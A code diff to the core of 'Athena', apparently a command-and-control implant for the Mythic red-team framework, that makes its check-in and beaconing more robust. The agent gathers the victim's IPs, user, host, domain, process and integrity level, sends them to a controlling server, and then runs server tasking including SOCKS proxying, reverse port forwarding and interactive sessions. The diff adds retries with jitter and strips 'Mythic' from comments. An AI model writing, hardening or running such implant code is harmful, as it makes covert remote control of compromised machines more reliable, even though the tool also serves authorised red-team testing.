@@ -16,20 +16,23 @@ namespace Agent
         private ILogger logger { get; set; }
         private ITaskManager taskManager { get; set; }
         private ITokenManager tokenManager { get; set; }
-        private IProfile _profile;
+        private IProfile? _profile;
 
         //Will need ISocksManager, IRpfwdManager, IForwarderManager
         public AthenaCore(IEnumerable<IProfile> profiles, ITaskManager taskManager, ILogger logger, IAgentConfig config, ITokenManager tokenManager, IEnumerable<IAgentMod> mods)
         {
-            this.profiles = profiles;
+            this.profiles = profiles ?? Enumerable.Empty<IProfile>();
             this.taskManager = taskManager;
             this.logger = logger;
             this.config = config;
             this.tokenManager = tokenManager;
-            this.mods = mods;
+            this.mods = mods ?? Enumerable.Empty<IAgentMod>();
 
             _profile = SelectProfile(99);
-            _profile.SetTaskingReceived += OnTaskingReceived;
+            if (_profile is not null)
+            {
+                _profile.SetTaskingReceived += OnTaskingReceived;
+            }
         }
         public async Task Start()
         {
@@ -40,12 +43,36 @@ namespace Agent
                     Environment.Exit(0);
                 }
 
+                if (this._profile is null)
+                {
+                    this.logger.Debug("No profile available to start.");
+                    return;
+                }
+
                 await this.ApplyMods();
-                await this.CheckIn();
+
+                const int maxCheckinRetries = 3;
+                bool checkedIn = false;
+                for (int attempt = 0; attempt < maxCheckinRetries && !checkedIn; attempt++)
+                {
+                    checkedIn = await this.CheckIn();
+                    if (!checkedIn && attempt < maxCheckinRetries - 1)
+                    {
+                        await Task.Delay(Misc.GetSleep(this.config.sleep, this.config.jitter) * 1000);
+                    }
+                }
+
+                if (!checkedIn)
+                {
+                    this.logger.Debug("CheckIn failed after retries.");
+                    return;
+                }
+
                 await this._profile.StartBeacon();
             }
-            catch(Exception e)
+            catch (Exception e)
             {
+                this.logger.Debug($"AthenaCore.Start error: {e.Message}");
             }
         }
 
@@ -70,36 +97,55 @@ namespace Agent
             }
         }
 
-        private IProfile SelectProfile(int index)
+        private IProfile? SelectProfile(int index)
         {
-            if (index == 99) //Default Value
+            var profileList = profiles.ToList();
+            if (profileList.Count == 0)
             {
-                Random random = new Random();
-
-                return profiles.ElementAt(random.Next(profiles.Count()));
+                return null;
             }
 
-            return profiles.ElementAt(index);
+            if (index == 99 || index < 0 || index >= profileList.Count) //Default Value
+            {
+                return profileList[Random.Shared.Next(profileList.Count)];
+            }
+
+            return profileList[index];
         }
 
         /// <summary>
-        /// Performa  check-in with the Mythic server
+        /// Perform check-in with the server
         /// </summary>
         public async Task<bool> CheckIn()
         {
+            if (_profile is null)
+            {
+                return false;
+            }
+
+            using var currentProcess = Process.GetCurrentProcess();
+            string hostName = Environment.MachineName;
+            try
+            {
+                hostName = Dns.GetHostName();
+            }
+            catch
+            {
+            }
+
             Checkin ct = new Checkin()
             {
                 action = "checkin",
                 ips = this.GetIPAddresses(),
                 os = Environment.OSVersion.ToString(),
                 user = Environment.UserName,
-                host = Dns.GetHostName(),
-                pid = Process.GetCurrentProcess().Id,
+                host = hostName,
+                pid = currentProcess.Id,
                 uuid = this.config.uuid,
                 architecture = Misc.GetArch(),
                 domain = Environment.UserDomainName,
                 integrity_level = tokenManager.getIntegrity(),
-                process_name = Process.GetCurrentProcess().ProcessName
+                process_name = currentProcess.ProcessName
             };
 
             try
@@ -123,7 +169,7 @@ namespace Agent
         }
 
         /// <summary>
-        /// Update the agent information on successful checkin with the Mythic server
+        /// Update the agent information on successful checkin
         /// </summary>
         /// <param name="res">CheckIn Response</param>
         private void updateAgentInfo(CheckinResponse res)
@@ -134,54 +180,70 @@ namespace Agent
         private List<string> GetIPAddresses()
         {
             List<string> ipAddresses = new List<string>();
-            var netInterface = NetworkInterface.GetAllNetworkInterfaces();
-
-            foreach(var netInf in netInterface)
+            try
             {
-                foreach (var ipProp in netInf.GetIPProperties().UnicastAddresses){
-                    ipAddresses.Add(ipProp.Address.ToString());
+                var netInterface = NetworkInterface.GetAllNetworkInterfaces();
+
+                foreach (var netInf in netInterface)
+                {
+                    foreach (var ipProp in netInf.GetIPProperties().UnicastAddresses)
+                    {
+                        ipAddresses.Add(ipProp.Address.ToString());
+                    }
                 }
+            }
+            catch (Exception e)
+            {
+                this.logger.Debug($"GetIPAddresses error: {e.Message}");
             }
             return ipAddresses;
         }
 
-        private async void OnTaskingReceived(object sender, TaskingReceivedArgs args)
+        private void OnTaskingReceived(object? sender, TaskingReceivedArgs args)
         {
-            //TODO: Try this
-            //Task proxyTask, socksTask, rpfwdTask, delegatesTask;
-            if(args.tasking_response is null)
+            try
             {
-                return;
-            }
-
-            _ = this.taskManager.HandleProxyResponses("socks", args.tasking_response.socks);
-
-            if (args.tasking_response.rpfwd is not null)
-            {
-                _ =this.taskManager.HandleProxyResponses("rportfwd", args.tasking_response.rpfwd);
-            }
-
-            if (args.tasking_response.tasks is not null)
-            {
-                Parallel.ForEach(args.tasking_response.tasks, async task =>
+                if (args?.tasking_response is null)
                 {
-                    _ = this.taskManager.StartTaskAsync(new ServerJob(task));
-                });
-            }
+                    return;
+                }
 
-            if (args.tasking_response.delegates is not null)
-            {
-                _ = this.taskManager.HandleDelegateResponses(args.tasking_response.delegates);
-            }
+                if (args.tasking_response.socks is { Count: > 0 })
+                {
+                    _ = this.taskManager.HandleProxyResponses("socks", args.tasking_response.socks);
+                }
 
-            if(args.tasking_response.responses is not null)
-            {
-                _ = this.taskManager.HandleServerResponses(args.tasking_response.responses);
-            }
+                if (args.tasking_response.rpfwd is { Count: > 0 })
+                {
+                    _ = this.taskManager.HandleProxyResponses("rportfwd", args.tasking_response.rpfwd);
+                }
 
-            if(args.tasking_response.interactive is not null)
+                if (args.tasking_response.tasks is not null)
+                {
+                    foreach (var task in args.tasking_response.tasks)
+                    {
+                        _ = this.taskManager.StartTaskAsync(new ServerJob(task));
+                    }
+                }
+
+                if (args.tasking_response.delegates is not null)
+                {
+                    _ = this.taskManager.HandleDelegateResponses(args.tasking_response.delegates);
+                }
+
+                if (args.tasking_response.responses is not null)
+                {
+                    _ = this.taskManager.HandleServerResponses(args.tasking_response.responses);
+                }
+
+                if (args.tasking_response.interactive is not null)
+                {
+                    _ = this.taskManager.HandleInteractiveResponses(args.tasking_response.interactive);
+                }
+            }
+            catch (Exception e)
             {
-                _ = this.taskManager.HandleInteractiveResponses(args.tasking_response.interactive);
+                this.logger.Debug($"OnTaskingReceived error: {e.Message}");
             }
         }
         //Is this correct?
